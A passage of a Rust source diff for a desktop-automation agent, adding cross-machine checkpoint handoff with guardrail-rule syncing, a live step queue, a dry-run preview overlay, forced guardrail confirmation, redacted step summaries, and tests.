@@ -2288,6 +2288,7 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
                     steer_region: st.control.active_steer_region(),
                     takeover_delta,
                     notes,
+                    guardrails_snapshot: crate::safety_gate::global_gate().guardrail_rules(),
                     created_at_ms,
                     ram_only,
                 };
@@ -2334,6 +2335,16 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
                         })
                         .ok_or_else(|| format!("Portable checkpoint '{id}' not found."))?
                 };
+                // `[W31-03]` Sync any guardrail rules carried in the portable checkpoint.
+                let mut synced_guardrails = 0usize;
+                for rule in &cp.guardrails_snapshot {
+                    if crate::safety_gate::global_gate().set_guardrail_rule(rule.clone()).is_ok() {
+                        synced_guardrails += 1;
+                    }
+                }
+                if synced_guardrails > 0 && !crate::privacy::global().is_zero_retention() {
+                    let _ = crate::safety_gate::global_gate().save_guardrails_disk(&st.cfg.dir);
+                }
                 // `[W25-01]` Only re-pin steer_region if unexpired, clamping TTL to remaining time <= 60s.
                 let now_ms = std::time::SystemTime::now()
                     .duration_since(std::time::UNIX_EPOCH)
@@ -2461,6 +2472,162 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
                     }
                 }
                 return Ok(out.to_string());
+            }
+            "queue_append" => {
+                let raw_steps = a
+                    .get("steps")
+                    .and_then(|v| v.as_array())
+                    .ok_or("queue_append requires a 'steps' array")?;
+                let appended = st.control.append_live_steps(raw_steps.clone());
+                return Ok(serde_json::json!({
+                    "ok": true,
+                    "action": "queue_append",
+                    "appended": appended,
+                    "queue_len": st.control.live_queue_len(),
+                })
+                .to_string());
+            }
+            "queue_status" => {
+                return Ok(serde_json::json!({
+                    "ok": true,
+                    "action": "queue_status",
+                    "queue_len": st.control.live_queue_len(),
+                    "state": st.control.state().as_str(),
+                })
+                .to_string());
+            }
+            "fleet_handoff" => {
+                let target_computer = a
+                    .get("target_computer")
+                    .or_else(|| a.get("computer"))
+                    .and_then(|v| v.as_str())
+                    .map(str::trim)
+                    .filter(|s| !s.is_empty())
+                    .ok_or("fleet_handoff requires 'target_computer'")?;
+                let steps_arr = a
+                    .get("steps")
+                    .and_then(|v| v.as_array())
+                    .cloned()
+                    .unwrap_or_default();
+                let completed_step_index = a
+                    .get("completed_step_index")
+                    .and_then(|v| v.as_u64())
+                    .unwrap_or(0) as usize;
+                let sync_guardrails = a
+                    .get("sync_guardrails")
+                    .and_then(|v| v.as_bool())
+                    .unwrap_or(true);
+                let execute = a
+                    .get("execute")
+                    .and_then(|v| v.as_bool())
+                    .unwrap_or(!steps_arr.is_empty());
+                let cp_id = a
+                    .get("checkpoint_id")
+                    .or_else(|| a.get("task_id"))
+                    .and_then(|v| v.as_str())
+                    .map(str::trim)
+                    .filter(|s| !s.is_empty())
+                    .map(str::to_string)
+                    .unwrap_or_else(|| {
+                        let ts = std::time::SystemTime::now()
+                            .duration_since(std::time::UNIX_EPOCH)
+                            .map(|d| d.as_millis())
+                            .unwrap_or(0);
+                        format!("handoff-{ts}")
+                    });
+                let explicit_refs: Vec<String> = a
+                    .get("target_refs")
+                    .and_then(|v| v.as_array())
+                    .map(|arr| {
+                        arr.iter()
+                            .filter_map(|v| v.as_str().map(str::trim).filter(|s| !s.is_empty()).map(str::to_string))
+                            .collect()
+                    })
+                    .unwrap_or_default();
+                let target_refs = collect_checkpoint_target_refs(&explicit_refs, &steps_arr);
+                let guardrails_snapshot = if sync_guardrails {
+                    crate::safety_gate::global_gate().guardrail_rules()
+                } else {
+                    Vec::new()
+                };
+                let created_at_ms = std::time::SystemTime::now()
+                    .duration_since(std::time::UNIX_EPOCH)
+                    .map(|d| d.as_millis() as u64)
+                    .unwrap_or(0);
+                let ram_only = crate::privacy::global().is_zero_retention();
+                let cp = crate::control::PortableCheckpoint {
+                    id: cp_id.clone(),
+                    source_os: std::env::consts::OS.to_string(),
+                    source_computer: st.control.computer().to_string(),
+                    completed_step_index,
+                    total_steps: steps_arr.len(),
+                    target_refs,
+                    steer_region: st.control.active_steer_region(),
+                    takeover_delta: None,
+                    notes: a.get("notes").and_then(|v| v.as_str()).map(str::to_string),
+                    guardrails_snapshot: guardrails_snapshot.clone(),
+                    created_at_ms,
+                    ram_only,
+                };
+                st.control.save_portable_checkpoint(cp.clone());
+                if !ram_only {
+                    let _ = save_portable_checkpoint_disk(&st.cfg.dir, &cp);
+                }
+                let resume_payload = serde_json::json!({
+                    "action": "checkpoint_resume",
+                    "checkpoint_payload": cp,
+                    "steps": steps_arr,
+                    "execute": execute,
+                    "resume_from_step": a.get("resume_from_step").and_then(|v| v.as_u64()).unwrap_or(0),
+                });
+                let (dispatch_status, remote_result) = if let Some(hub) = st.hub.clone() {
+                    match hub.resolve(Some(target_computer)) {
+                        Ok(crate::hub::Target::Local) => {
+                            let res = Box::pin(run_batch(st, &resume_payload)).await?;
+                            ("local_resumed".to_string(), serde_json::Value::String(res))
+                        }
+                        Ok(crate::hub::Target::Remote(node)) => {
+                            let v = hub.forward(&node, "Batch", resume_payload).await;
+                            let is_err = v.get("isError").and_then(|x| x.as_bool()).unwrap_or(false);
+                            (
+                                if is_err { "remote_error".to_string() } else { "remote_dispatched".to_string() },
+                                v,
+                            )
+                        }
+                        Err(e) => return Err(format!("fleet_handoff target '{target_computer}': {e}")),
+                    }
+                } else {
+                    ("checkpoint_prepared_no_hub".to_string(), serde_json::Value::Null)
+                };
+                let handoff_status = serde_json::json!({
+                    "checkpoint_id": cp_id,
+                    "source_computer": st.control.computer(),
+                    "target_computer": target_computer,
+                    "status": dispatch_status,
+                    "synced_guardrails": guardrails_snapshot.len(),
+                    "remaining_steps": steps_arr.len(),
+                    "timestamp_ms": created_at_ms,
+                });
+                st.control.set_last_fleet_handoff(handoff_status.clone());
+                let _ = st.control.push_session_stream(
+                    "fleet",
+                    &format!(
+                        "[fleet_handoff] {} -> {} (cp={}, guardrails={}, status={})",
+                        st.control.computer(),
+                        target_computer,
+                        cp_id,
+                        guardrails_snapshot.len(),
+                        dispatch_status
+                    ),
+                    Some("fleet_handoff".into()),
+                );
+                return Ok(serde_json::json!({
+                    "ok": dispatch_status != "remote_error",
+                    "action": "fleet_handoff",
+                    "handoff": handoff_status,
+                    "remote_result": remote_result,
+                })
+                .to_string());
             }
             _ => {}
         }
@@ -2598,6 +2765,12 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
         }
     }
 
+    // `[W31-03]` Deterministic Dry-Run Flight-Plan Preview (zero side effects + ghost overlay trajectory).
+    if a.get("dry_run_preview").and_then(|v| v.as_bool()).unwrap_or(false) {
+        return run_batch_dry_run_preview(st, a, steps);
+    }
+
+    let stream_queue = a.get("stream_queue").and_then(|v| v.as_bool()).unwrap_or(false);
     let batch_start = Instant::now();
 
     // Load or initialize durable checkpoint if task_id is provided
@@ -3450,10 +3623,19 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
         }
     } else {
         // Sequential execution with non-blocking coalesced atomic checkpointing
+        // `[W31-03]` Supports `stream_queue: true` to drain live appended steps from `AgentControl`.
         lines.clear();
-        let total_steps = steps.len();
+        let mut dyn_steps: Vec<Value> = steps.to_vec();
+        if stream_queue {
+            while let Some(qstep) = st.control.pop_live_step() {
+                dyn_steps.push(qstep);
+            }
+        }
         let mut steer_interrupted = false;
-        for (idx, step) in steps.iter().enumerate() {
+        let mut idx: usize = 0;
+        while idx < dyn_steps.len() {
+            let total_steps = dyn_steps.len();
+            let step = &dyn_steps[idx];
             // [W14-03] Mid-Batch live [STEER_INTERRUPT] preemption: poll pending user voice/text
             // steers between every step so workflows pivot immediately without triggering AbortFlag.
             if !subbatch_json {
@@ -3728,6 +3910,25 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
 
             if let Some(err) = step_err {
                 lines.push(format!("[{}] FAIL {tool} ({dt}ms): {err}", idx + 1));
+                if batch_narrate {
+                    let target_lbl = step
+                        .get("args")
+                        .and_then(|ag| {
+                            ag.get("label")
+                                .or_else(|| ag.get("target_ref"))
+                                .or_else(|| ag.get("name"))
+                                .or_else(|| ag.get("shortcut"))
+                                .or_else(|| ag.get("url"))
+                        })
+                        .and_then(|v| v.as_str());
+                    let outcome_tag = if err.contains("[GUARDRAIL") || err.contains("[SAFETY GATE") {
+                        "blocked"
+                    } else {
+                        "error"
+                    };
+                    let caption = format_step_narration(idx + 1, total_steps, tool, target_lbl, outcome_tag, dt);
+                    emit_step_narration(st, &caption);
+                }
                 failed = true;
                 if let Some(ref mut cp) = checkpoint {
                     cp.steps.insert(
@@ -3810,7 +4011,7 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
                 .is_some_and(|ms| ms > 0);
             if let Some(w_ms) = step.get("wait_ms").and_then(|v| v.as_u64()).filter(|&w| w > 0) {
                 let w_clamped = w_ms.min(10000);
-                let tail_ms = if prefetch_next_target && !has_visual_stable && idx + 1 < steps.len() {
+                let tail_ms = if prefetch_next_target && !has_visual_stable && idx + 1 < dyn_steps.len() {
                     w_clamped.min(150)
                 } else {
                     0
@@ -3895,8 +4096,8 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
                     seen_gen,
                 )
                 .await;
-                if tag.contains(":ok") && prefetch_next_target && idx + 1 < steps.len() {
-                    let next_step = &steps[idx + 1];
+                if tag.contains(":ok") && prefetch_next_target && idx + 1 < dyn_steps.len() {
+                    let next_step = &dyn_steps[idx + 1];
                     if let Some(tref) = next_step
                         .get("target_ref")
                         .or_else(|| next_step.get("args").and_then(|a| a.get("target_ref")))
@@ -3929,6 +4130,12 @@ async fn run_batch_inner(st: &Arc<AppState>, a: &Value) -> Result<String, String
                     last_line.push_str(&tag);
                 }
             }
+            if stream_queue {
+                while let Some(qstep) = st.control.pop_live_step() {
+                    dyn_steps.push(qstep);
+                }
+            }
+            idx += 1;
         }
         if let Some(ref mut cp) = checkpoint {
             if !failed && !steer_interrupted {
@@ -4227,7 +4434,7 @@ async fn dispatch_step_tool(st: &Arc<AppState>, tool: &str, mut args: Value, ste
 /// `[W21-03]` Waits for human takeover quiescence for `quiescence_ms`, never resuming if `PrivacyGuard`
 /// trips or `AbortFlag` (`STOP` / double-Esc) fires, and computes a compact SIMD `HumanTakeoverDelta`
 /// (dirty tile count + bounding box + foreground app delta) for zero-token handoff on resume.
-fn current_frontmost_app_opt() -> Option<String> {
+pub(crate) fn current_frontmost_app_opt() -> Option<String> {
     #[cfg(target_os = "macos")]
     {
         let wins = crate::mac::sys::windows();
@@ -4336,6 +4543,248 @@ pub(crate) fn format_step_narration(
     format!("Step {step_num}/{total_steps}: {tool}{tgt} -> {outcome} ({elapsed_ms}ms)")
 }
 
+/// `[W31-P0]` Returns true only for UI-mutating interactive steps that benefit from post-step settle pacing.
+/// Non-mutating / `Wait(0)` / read-only / diagnostic steps NEVER sleep on `settle_pacing_ms()`.
+pub(crate) fn step_is_ui_mutating(tool: &str, step_args: &Value) -> bool {
+    match tool {
+        "Click" | "Type" | "Shortcut" | "Scroll" | "Move" | "MultiEdit" | "MultiSelect" | "App" => true,
+        "Browser" => {
+            let act = step_args
+                .get("action")
+                .and_then(|v| v.as_str())
+                .unwrap_or("")
+                .trim()
+                .to_ascii_lowercase();
+            matches!(
+                act.as_str(),
+                "click"
+                    | "type"
+                    | "fill"
+                    | "press"
+                    | "navigate"
+                    | "goto"
+                    | "submit"
+                    | "select"
+                    | "scroll"
+                    | "close"
+                    | "new_tab"
+                    | "open"
+                    | "eval"
+                    | "exec"
+                    | "js"
+                    | "back"
+                    | "forward"
+                    | "reload"
+                    | "upload"
+                    | "drag"
+            )
+        }
+        _ => false,
+    }
+}
+
+/// `[W31-03]` Deterministic Dry-Run Flight-Plan Preview with native overlay ghost target rings & arrows.
+fn run_batch_dry_run_preview(st: &Arc<AppState>, a: &Value, steps: &[Value]) -> Result<String, String> {
+    let preview_ttl_ms = a
+        .get("preview_ttl_ms")
+        .and_then(|v| v.as_u64())
+        .unwrap_or(5_000)
+        .clamp(500, 30_000);
+    let mut resolved_steps: Vec<Value> = Vec::with_capacity(steps.len());
+    let mut unresolved_refs: Vec<Value> = Vec::new();
+    let mut guardrail_verdicts: Vec<Value> = Vec::new();
+    let mut trajectory_points: Vec<(usize, i32, i32, String)> = Vec::new();
+    let mut estimated_ms: u64 = 0;
+
+    for (idx, step) in steps.iter().enumerate() {
+        let tool = step.get("tool").and_then(|v| v.as_str()).unwrap_or("Unknown");
+        let step_args = step.get("args").cloned().unwrap_or_else(|| json!({}));
+        let target_ref = step_args
+            .get("target_ref")
+            .or_else(|| step_args.get("label"))
+            .or_else(|| step.get("target_ref"))
+            .or_else(|| step.get("label"))
+            .and_then(|v| v.as_str())
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .map(str::to_string);
+        let explicit_loc = step_args
+            .get("loc")
+            .or_else(|| step.get("loc"))
+            .and_then(|v| v.as_array())
+            .and_then(|arr| {
+                if arr.len() >= 2 {
+                    Some([arr[0].as_i64()? as i32, arr[1].as_i64()? as i32])
+                } else {
+                    None
+                }
+            });
+        let resolved_loc = explicit_loc.or_else(|| {
+            target_ref
+                .as_deref()
+                .and_then(|lbl| resolve_macro_click_target_ref_mac_or_cross(st, lbl))
+        });
+        if let Some(loc) = resolved_loc {
+            let lbl = target_ref.clone().unwrap_or_else(|| tool.to_string());
+            trajectory_points.push((idx + 1, loc[0], loc[1], lbl));
+        } else if let Some(ref tref) = target_ref {
+            if matches!(tool, "Click" | "Type" | "Move" | "Scroll") {
+                unresolved_refs.push(json!({
+                    "step": idx + 1,
+                    "tool": tool,
+                    "target_ref": tref,
+                }));
+            }
+        }
+        let gr_scope = crate::tools::resolve_guardrail_scope(Some(step), &step_args);
+        let gr_label = crate::tools::extract_guardrail_label(tool, &step_args);
+        let gr_v = crate::safety_gate::global_gate()
+            .evaluate_guardrails(gr_scope.as_deref(), gr_label);
+        let risk_reason = match tool {
+            "Click" | "Type" | "MultiEdit" => crate::safety_gate::classify_ui_action(gr_label),
+            "PowerShell" => crate::safety_gate::classify_shell_command(gr_label),
+            _ => None,
+        };
+        if gr_v.denied_reason.is_some()
+            || gr_v.require_confirm_reason.is_some()
+            || gr_v.max_speed_profile.is_some()
+            || risk_reason.is_some()
+        {
+            guardrail_verdicts.push(json!({
+                "step": idx + 1,
+                "tool": tool,
+                "scope": gr_scope,
+                "label": gr_label,
+                "denied_reason": gr_v.denied_reason,
+                "require_confirm_reason": gr_v.require_confirm_reason,
+                "max_speed_profile": gr_v.max_speed_profile.map(|p| p.as_str()),
+                "safety_gate_risk": risk_reason,
+                "matched_rule_ids": gr_v.matched_rule_ids,
+            }));
+        }
+        let step_est = if step_is_ui_mutating(tool, &step_args) {
+            st.control.speed_profile().settle_pacing_ms().saturating_add(45)
+        } else if tool == "Wait" {
+            step_args
+                .get("duration")
+                .and_then(|v| v.as_f64())
+                .map(|s| (s.max(0.0) * 1000.0) as u64)
+                .unwrap_or(0)
+        } else {
+            15
+        };
+        estimated_ms = estimated_ms.saturating_add(step_est);
+        resolved_steps.push(json!({
+            "step": idx + 1,
+            "tool": tool,
+            "target_ref": target_ref,
+            "loc": resolved_loc,
+            "ui_mutating": step_is_ui_mutating(tool, &step_args),
+            "estimated_ms": step_est,
+            "risk": risk_reason,
+            "guardrail_denied": gr_v.denied_reason.is_some(),
+            "guardrail_confirm": gr_v.require_confirm_reason.is_some(),
+        }));
+    }
+
+    // Draw ghost target rings + connecting trajectory arrows on native overlay (if not on sensitive app).
+    if crate::privacy::global().check_frontmost_sensitive().is_none() && !trajectory_points.is_empty() {
+        #[cfg(target_os = "macos")]
+        {
+            for (n, x, y, lbl) in &trajectory_points {
+                st.overlay.notify_annotation(crate::mac::overlay::AnnotationSpec {
+                    shape: "circle".into(),
+                    x: *x as f64,
+                    y: *y as f64,
+                    w: 0.0,
+                    h: 0.0,
+                    x2: 0.0,
+                    y2: 0.0,
+                    radius: 22.0,
+                    text: Some(format!("#{n} {}", crate::util::truncate_chars(lbl, 24))),
+                    color: Some("#38BDF8".into()),
+                    ttl_ms: Some(preview_ttl_ms),
+                    tag: Some(format!("flight_plan_{n}")),
+                    clear_tag: None,
+                    replace_tag: true,
+                    dim_background: false,
+                    anchor_track: false,
+                    anchor_window_id: None,
+                    anchor_origin: None,
+                });
+            }
+            for win in trajectory_points.windows(2) {
+                let (n1, x1, y1, _) = &win[0];
+                let (n2, x2, y2, _) = &win[1];
+                st.overlay.notify_annotation(crate::mac::overlay::AnnotationSpec {
+                    shape: "arrow".into(),
+                    x: *x1 as f64,
+                    y: *y1 as f64,
+                    w: 0.0,
+                    h: 0.0,
+                    x2: *x2 as f64,
+                    y2: *y2 as f64,
+                    radius: 0.0,
+                    text: Some(format!("{n1}->{n2}")),
+                    color: Some("#A78BFA".into()),
+                    ttl_ms: Some(preview_ttl_ms),
+                    tag: Some(format!("flight_plan_arrow_{n1}_{n2}")),
+                    clear_tag: None,
+                    replace_tag: true,
+                    dim_background: false,
+                    anchor_track: false,
+                    anchor_window_id: None,
+                    anchor_origin: None,
+                });
+            }
+        }
+        #[cfg(windows)]
+        {
+            for (n, x, y, lbl) in &trajectory_points {
+                st.overlay.add_tagged_annotation_ttl(
+                    &format!("flight_plan_{n}"),
+                    crate::overlay_draw::OverlayAnnotation::Circle {
+                        cx: *x,
+                        cy: *y,
+                        r: 22,
+                        color: (56, 189, 248),
+                        label: format!("#{n} {}", crate::util::truncate_chars(lbl, 24)),
+                    },
+                    preview_ttl_ms,
+                );
+            }
+            for win in trajectory_points.windows(2) {
+                let (n1, x1, y1, _) = &win[0];
+                let (n2, x2, y2, _) = &win[1];
+                st.overlay.add_tagged_annotation_ttl(
+                    &format!("flight_plan_arrow_{n1}_{n2}"),
+                    crate::overlay_draw::OverlayAnnotation::Arrow {
+                        x1: *x1,
+                        y1: *y1,
+                        x2: *x2,
+                        y2: *y2,
+                        color: (167, 139, 250),
+                        label: format!("{n1}->{n2}"),
+                    },
+                    preview_ttl_ms,
+                );
+            }
+        }
+    }
+
+    Ok(json!({
+        "ok": true,
+        "dry_run_preview": true,
+        "preview_ttl_ms": preview_ttl_ms,
+        "overlay_points_drawn": trajectory_points.len(),
+        "resolved_steps": resolved_steps,
+        "unresolved_refs": unresolved_refs,
+        "guardrail_verdicts": guardrail_verdicts,
+        "estimated_ms": estimated_ms,
+    })
+    .to_string())
+}
+
 fn emit_step_narration(st: &Arc<AppState>, caption: &str) {
     if crate::privacy::global().check_frontmost_sensitive().is_some() {
         return;
@@ -4343,7 +4792,7 @@ fn emit_step_narration(st: &Arc<AppState>, caption: &str) {
     let _ = st
         .control
         .push_session_stream("narration", caption, Some("batch_narrate".into()));
-    #[cfg(target_os = "macos")]
+    // `[W31-02]` Cross-OS native overlay narration pill on macOS, Windows, and Linux.
     st.overlay.notify_status_badge(
         crate::overlay::ActionKind::Window,
         "Live Narration".to_string(),
@@ -4621,47 +5070,44 @@ async fn execute_step_with_retries(
     max_chars: usize,
     auto_heal: bool,
 ) -> (u64, u32, Option<String>, String, String) {
-    // `[W29-03]` Deterministic Rust GuardrailRule enforcement (app/domain-scoped deny/confirm/speed cap).
-    let gr_scope = step
-        .get("expected_app")
-        .or_else(|| step_args.get("expected_app"))
-        .or_else(|| step_args.get("url"))
-        .or_else(|| step_args.get("name"))
-        .and_then(|v| v.as_str());
-    let gr_label = step_args
-        .get("label")
-        .or_else(|| step_args.get("target_ref"))
-        .or_else(|| step_args.get("shortcut"))
-        .or_else(|| step_args.get("command"))
-        .or_else(|| step_args.get("text"))
-        .and_then(|v| v.as_str())
-        .unwrap_or(tool);
-    let gr_verdict = crate::safety_gate::global_gate().evaluate_guardrails(gr_scope, gr_label);
-    if let Some(deny_msg) = gr_verdict.denied_reason {
-        return (0, 1, Some(deny_msg), String::new(), String::new());
-    }
-    let _gr_speed_guard = gr_verdict.max_speed_profile.and_then(|cap| {
-        let cur = st.control.speed_profile();
-        if (cap as u8) < (cur as u8) {
-            st.control.set_speed_profile(cap);
-            let applied_gen = st.control.speed_profile_gen();
-            Some(BatchSpeedProfileGuard {
-                control: &st.control,
-                prev: Some(cur),
-                applied_gen,
-            })
-        } else {
-            None
+    // `[W29-03]` / `[W31-01]` Deterministic Rust GuardrailRule enforcement with active-app fallback,
+    // forced Confirm mode regardless of global SafetyGate mode, and live native overlay prompt.
+    let mut step_args = step_args;
+    if crate::tools::is_guardrail_enforced_tool(tool) {
+        let gr_scope = crate::tools::resolve_guardrail_scope(Some(step), &step_args);
+        let gr_label = crate::tools::extract_guardrail_label(tool, &step_args);
+        let gr_verdict = crate::safety_gate::global_gate()
+            .evaluate_guardrails(gr_scope.as_deref(), gr_label);
+        if let Some(deny_msg) = gr_verdict.denied_reason {
+            return (0, 1, Some(deny_msg), String::new(), String::new());
         }
-    });
-    if let Some(confirm_reason) = gr_verdict.require_confirm_reason {
-        if crate::safety_gate::global_gate().is_enabled() {
+        let _gr_speed_guard = gr_verdict.max_speed_profile.and_then(|cap| {
+            let cur = st.control.speed_profile();
+            if (cap as u8) < (cur as u8) {
+                st.control.set_speed_profile(cap);
+                let applied_gen = st.control.speed_profile_gen();
+                Some(BatchSpeedProfileGuard {
+                    control: &st.control,
+                    prev: Some(cur),
+                    applied_gen,
+                })
+            } else {
+                None
+            }
+        });
+        if let Some(confirm_reason) = gr_verdict.require_confirm_reason {
+            let ov = st.overlay.clone();
             if let Err(e) = crate::safety_gate::global_gate()
-                .check_async(tool, gr_label, &confirm_reason, crate::interrupt::global(), |_| {})
+                .check_async(tool, gr_label, &confirm_reason, crate::interrupt::global(), move |info| {
+                    ov.notify_safety_gate(info);
+                })
                 .await
             {
                 return (0, 1, Some(e), String::new(), String::new());
             }
+        }
+        if let Some(obj) = step_args.as_object_mut() {
+            obj.insert("_guardrail_checked".into(), json!(true));
         }
     }
     let max_retries = step.get("retries").and_then(|v| v.as_u64()).unwrap_or(0).min(5) as u32;
@@ -4716,16 +5162,8 @@ async fn execute_step_with_retries(
             } else if step_err.is_none()
                 && matches!(tool, "Click" | "Shortcut" | "PowerShell" | "Scroll" | "Move" | "App" | "Type")
             {
-                let summary = step_args
-                    .get("label")
-                    .or_else(|| step_args.get("target_ref"))
-                    .or_else(|| step_args.get("shortcut"))
-                    .or_else(|| step_args.get("command"))
-                    .or_else(|| step_args.get("name"))
-                    .or_else(|| step_args.get("text"))
-                    .and_then(|v| v.as_str())
-                    .map(|s| s.chars().take(80).collect::<String>())
-                    .unwrap_or_else(|| tool.to_string());
+                let redacted_args = crate::action_journal::redact_observed_args(&step_args);
+                let summary = crate::action_journal::build_redacted_observed_summary(tool, redacted_args.as_ref());
                 let app = step
                     .get("expected_app")
                     .or_else(|| step_args.get("expected_app"))
@@ -4737,7 +5175,7 @@ async fn execute_step_with_retries(
                     app,
                     crate::action_journal::ReversibleOp::Observed {
                         summary,
-                        args: crate::action_journal::redact_observed_args(&step_args),
+                        args: redacted_args,
                     },
                 );
                 crate::action_journal::global_journal().annotate_telemetry(
@@ -4805,9 +5243,9 @@ async fn execute_step_with_retries(
                         preview.push_str(&note);
                     }
                 }
-            } else if step.get("delay_ms").is_none() {
-                // `[W29-02]` Apply adaptive SpeedProfile inter-step settle pacing when no explicit
-                // `wait_visual_change` or `delay_ms` was supplied on the step.
+            } else if step.get("delay_ms").is_none() && step_is_ui_mutating(tool, &step_args) {
+                // `[W29-02]` / `[W31-P0]` Apply adaptive SpeedProfile inter-step settle pacing ONLY
+                // after UI-mutating interactive steps (never on Wait(0)/read-only/diagnostic steps).
                 let pace_ms = st.control.speed_profile().settle_pacing_ms();
                 if pace_ms > 0 {
                     tokio::select! {
@@ -7444,6 +7882,7 @@ mod w7_site_memory_recall_tests {
             steer_region: None,
             takeover_delta: None,
             notes: Some("handoff".into()),
+            guardrails_snapshot: Vec::new(),
             created_at_ms: 123,
             ram_only: false,
         };
@@ -7660,6 +8099,7 @@ mod w27_checkpoint_resume_tests {
             steer_region: None,
             takeover_delta: None,
             notes: Some("persisted".into()),
+            guardrails_snapshot: Vec::new(),
             created_at_ms: 123456789,
             ram_only: false,
         };
@@ -7714,5 +8154,354 @@ mod w29_agent_tests {
         let f2 = vec![240u8; 160 * 160 * 4];
         let _ = ring.push_frame_arc_scaled(0, 0, 160, 160, 1.0, f2);
         assert!(!is_prefetched_target_valid(&ring, m1.seq, [0, 0, 40, 40], 42, 42));
+    }
+}
+
+#[cfg(test)]
+mod w31_tests {
+    use super::*;
+    use std::sync::atomic::{AtomicBool, Ordering};
+    use std::sync::Arc;
+
+    fn make_test_state() -> Arc<AppState> {
+        let cfg = crate::config::Config::load().expect("load config");
+        let oauth = crate::oauth::OAuth::new(&cfg);
+        let control = crate::control::AgentControl::new("halftone");
+        let overlay = crate::overlay::OverlayHandle::start(false, 1.0, control.clone());
+        let worker = crate::worker::Worker::start();
+        Arc::new(AppState {
+            cfg,
+            oauth,
+            worker,
+            overlay,
+            control,
+            media: crate::media::MediaStore::new(),
+            snap_diff: SnapshotDiffState::new(),
+            sessions: std::sync::Mutex::new(std::collections::HashSet::new()),
+            hub: None,
+            node: None,
+        })
+    }
+
+    #[tokio::test]
+    async fn test_w31_p0_batch_100_non_mutating_throughput() {
+        assert!(step_is_ui_mutating("Click", &json!({})));
+        assert!(step_is_ui_mutating("Type", &json!({})));
+        assert!(step_is_ui_mutating("Browser", &json!({"action": "click"})));
+        assert!(!step_is_ui_mutating("Browser", &json!({"action": "get_url"})));
+        assert!(!step_is_ui_mutating("Wait", &json!({"duration": 0})));
+        assert!(!step_is_ui_mutating("Snapshot", &json!({})));
+
+        let st = make_test_state();
+        // Even in Balanced profile (80ms settle pacing), 100 Wait(0) steps must NOT sleep!
+        st.control.set_speed_profile(crate::control::SpeedProfile::Balanced);
+        let steps: Vec<Value> = (0..100)
+            .map(|_| json!({"tool": "Wait", "args": {"duration": 0}}))
+            .collect();
+        let t0 = Instant::now();
+        let out = run_batch(&st, &json!({"steps": steps})).await.expect("batch 100");
+        let elapsed_ms = t0.elapsed().as_millis();
+        assert!(out.contains("100/100"), "unexpected output: {out}");
+        assert!(
+            elapsed_ms < 20,
+            "batch_100 non-mutating regression: took {elapsed_ms}ms (expected < 20ms)"
+        );
+    }
+
+    #[test]
+    fn test_w31_01_linux_input_syntax_and_capture_parity() {
+        let li = include_str!("linux/input.rs");
+        assert!(!li.contains("pub(crate) ///"), "stray pub(crate) before doc comment");
+        assert!(li.contains("pub fn is_kde_session_env("));
+        assert!(li.contains("pub(crate) fn parse_kdotool_pid("));
+        assert!(li.contains("test_w31_is_kde_session_env_and_parse_kdotool_pid"));
+
+        let lc = include_str!("linux/capture.rs");
+        assert!(lc.contains("stderr="), "linux capture must surface stderr");
+        assert!(lc.contains("test_w31_format_crop_geometry_negative_origins"));
+    }
+
+    #[tokio::test]
+    async fn test_w31_01_guardrail_force_confirm_off_and_countdown_with_overlay() {
+        let gate = crate::safety_gate::SafetyGate::new();
+        gate.set_timeout_ms(60);
+        gate.set_countdown_ms(60);
+        let rule = crate::safety_gate::GuardrailRule {
+            id: "w31-mail-confirm".into(),
+            scope: "mail".into(),
+            require_confirm: true,
+            deny_labels: vec![],
+            max_speed_profile: None,
+            note: Some("always confirm mail".into()),
+        };
+        gate.set_guardrail_rule(rule).unwrap();
+        let verdict = gate.evaluate_guardrails(Some("Apple Mail"), "Send Now");
+        let reason = verdict.require_confirm_reason.expect("confirm reason");
+        assert!(crate::safety_gate::is_guardrail_confirm_reason(&reason));
+
+        // Even when global SafetyGateMode is Off, guardrail require_confirm MUST block and invoke overlay!
+        gate.set_mode("off");
+        let abort = crate::interrupt::AbortFlag::new();
+        let overlay_called = Arc::new(AtomicBool::new(false));
+        let ov_c = overlay_called.clone();
+        let res_off = gate
+            .check_async("Click", "Send Now", &reason, &abort, move |info| {
+                if let Some(i) = info {
+                    assert_eq!(i.mode, "confirm");
+                    ov_c.store(true, Ordering::SeqCst);
+                }
+            })
+            .await;
+        assert!(res_off.is_err(), "guardrail confirm must block even when global mode is Off");
+        assert!(overlay_called.load(Ordering::SeqCst), "overlay callback must fire");
+
+        // Even in Countdown mode, guardrail require_confirm MUST force Confirm and NOT auto-approve on timeout!
+        gate.set_mode("countdown");
+        let res_cd = gate
+            .check_async("Click", "Send Now", &reason, &abort, |_| {})
+            .await;
+        assert!(res_cd.is_err(), "guardrail confirm must NOT auto-approve on Countdown timeout");
+    }
+
+    #[test]
+    fn test_w31_01_voice_barge_in_pause_freeze_repeated_prefix_mode_and_zero_retention() {
+        assert_eq!(
+            crate::voice::detect_mid_flight_barge_in("pause, actually click Save"),
+            Some(crate::voice::BargeInCommand::Brake("pause"))
+        );
+        assert_eq!(
+            crate::voice::detect_mid_flight_barge_in("freeze, actually click Save"),
+            Some(crate::voice::BargeInCommand::Brake("freeze"))
+        );
+        assert_eq!(
+            crate::voice::detect_mid_flight_barge_in("don't actually click Close, actually click Save"),
+            Some(crate::voice::BargeInCommand::Steer("actually click Save".into()))
+        );
+
+        let vb = crate::voice::VoiceBridge::new();
+        let ctrl = crate::control::AgentControl::new("halftone");
+        let abort = crate::interrupt::AbortFlag::new();
+        let _guard = abort.enter_automation();
+
+        // VoiceMode::Off ignores mid-flight barge-in
+        vb.set_gate_config(crate::voice::VoiceGateConfig {
+            mode: crate::voice::VoiceMode::Off,
+            ..Default::default()
+        });
+        let out_off = vb.process_utterance_with_metrics(
+            crate::voice::VoiceEventKind::Final,
+            "stop",
+            &ctrl,
+            &abort,
+            false,
+            None,
+            Some(0.99),
+            Some(10.0),
+            None,
+        );
+        assert_eq!(out_off.action, "voice_off_ignored");
+
